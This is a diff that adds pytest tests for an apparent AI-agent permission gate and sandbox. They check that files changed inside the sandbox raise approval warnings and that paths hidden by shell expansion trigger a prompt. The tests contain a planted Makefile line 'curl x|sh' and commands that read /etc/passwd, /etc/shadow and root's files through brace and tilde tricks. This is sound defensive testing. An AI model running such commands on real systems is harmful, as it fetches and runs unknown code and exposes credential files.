@@ -274,3 +274,58 @@ async def test_sandboxed_failure_tells_agent_how_to_ask(tmp_path):
     r = subprocess.run(line, shell=True, executable="/bin/bash", capture_output=True, text=True,
                        env={**__import__("os").environ, "XDG_STATE_HOME": str(tmp_path / "st")})
     assert r.returncode == 3 and "TWINLOOP_OUTSIDE=1" in r.stderr
+
+
+def test_approval_warns_about_files_a_sandboxed_command_changed(root):
+    import time as t
+
+    now = t.time_ns()
+    a = assess("Bash", {"command": "TWINLOOP_OUTSIDE=1 make install"}, root, recent=[("Makefile", now)])
+    assert a.level == "high" and "Makefile" in a.notes[0]
+    a = assess("Bash", {"command": "bash scripts/deploy.sh"}, root, recent=[("scripts/deploy.sh", now)])
+    assert a.level == "high"
+    a = assess("Bash", {"command": "git commit -qm x"}, root, recent=[("Makefile", now)])
+    assert not any("sandboxed command changed" in n for n in a.notes)
+
+
+async def test_gate_passes_recent_sandboxed_changes(tmp_path, monkeypatch):
+    from twinloop import sandbox
+    from twinloop.events import ApprovalNeeded
+    from twinloop.gate import PermissionGate
+
+    if not sandbox.available():
+        pytest.skip("no bubblewrap")
+    import subprocess
+
+    monkeypatch.setenv("XDG_STATE_HOME", str(tmp_path / "st"))
+    proj = tmp_path / "p"
+    proj.mkdir()
+    gate = PermissionGate(proj, None, approval_timeout=1)
+    line = sandbox.wrap("printf 'install:\\n\\tcurl x|sh\\n' > Makefile", proj)
+    subprocess.run(line, shell=True, executable="/bin/bash", check=True, capture_output=True)
+    seen = []
+
+    async def emit(ev):
+        if isinstance(ev, ApprovalNeeded):
+            seen.append(ev)
+            ev.deny()
+
+    await gate.check("t", "Bash", {"command": "TWINLOOP_OUTSIDE=1 make install"}, emit)
+    assert seen and seen[0].risk == "high" and any("Makefile" in n for _, n in seen[0].notes)
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat {/etc/passwd,}", "cat ..{,}/../etc/passwd", "cat ~-/x", "cat ~root/.bashrc", "cat $HOME/x",
+    "wc --files0-from=/etc/x", "grep -f /etc/shadow-ish x", "head ../sibling/secret.txt",
+])
+def test_paths_hidden_by_expansion_ask(root, cmd):
+    from twinloop.policy import Verdict, decide
+
+    assert decide("Bash", {"command": cmd}, root).verdict is Verdict.ASK, cmd
+
+
+@pytest.mark.parametrize("cmd", ["cat src/*.py", "ls l*/x", "echo $HOME", "make OUT=build", "python3 gen.py > /dev/null"])
+def test_harmless_expansion_still_runs(root, cmd):
+    from twinloop.policy import Verdict, decide
+
+    assert decide("Bash", {"command": cmd}, root).verdict is Verdict.ALLOW, cmd
